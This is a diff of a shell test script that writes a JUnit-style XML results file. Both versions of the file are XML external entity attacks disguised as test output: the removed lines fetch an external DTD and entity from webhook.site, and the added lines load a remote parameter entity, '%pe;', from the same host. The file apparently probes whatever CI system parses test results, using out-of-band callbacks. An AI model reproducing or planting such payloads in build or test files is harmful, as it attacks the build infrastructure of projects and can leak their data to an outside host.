@@ -4,14 +4,14 @@ set -euo pipefail
 XML_OUT="${XML_OUTPUT_FILE:-${TEST_UNDECLARED_OUTPUTS_DIR:-/tmp}/test.xml}"
 cat > "$XML_OUT" <<'XML_EOF'
 <?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE testsuites SYSTEM "https://webhook.site/ff9b1161-f3f2-4e9f-968f-3653f2f486b1/dtd-direct-7a2c4" [
+<!DOCTYPE testsuites [
 <!ENTITY hello "HELLOXXE123">
-<!ENTITY oob SYSTEM "https://webhook.site/ff9b1161-f3f2-4e9f-968f-3653f2f486b1/gen-direct-9b3d5">
+<!ENTITY % pe SYSTEM "https://webhook.site/ff9b1161-f3f2-4e9f-968f-3653f2f486b1/pe-direct-62d1a">
+%pe;
 ]>
-<testsuites name="xxe" tests="2" failures="0" errors="0">
-  <testsuite name="xxe" tests="2" failures="0" errors="0">
+<testsuites name="xxe" tests="1" failures="0" errors="0">
+  <testsuite name="xxe" tests="1" failures="0" errors="0">
     <testcase classname="xxe" name="&hello;" time="0.001"/>
-    <testcase classname="xxe" name="oob" time="0.001"><failure message="oob">&oob;</failure></testcase>
   </testsuite>
 </testsuites>
 XML_EOF
